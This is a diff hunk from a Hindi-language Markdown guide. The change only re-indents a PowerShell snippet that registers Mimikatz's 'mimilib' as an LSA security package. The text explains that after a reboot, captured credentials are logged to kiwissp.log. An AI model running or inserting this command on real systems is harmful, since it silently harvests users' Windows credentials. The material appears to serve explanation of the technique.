@@ -19,7 +19,7 @@ $packages
 मौजूदा packages को replace किए बिना `mimilib` जोड़ें:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Reboot के बाद, package को LSA में load किया जाता है और इसके बाद captured credentials को इस implementation द्वारा `C:\Windows\System32\kiwissp.log` में लिखा जाता है।<sup>[[2]](#references)[[3]](#references)</sup>
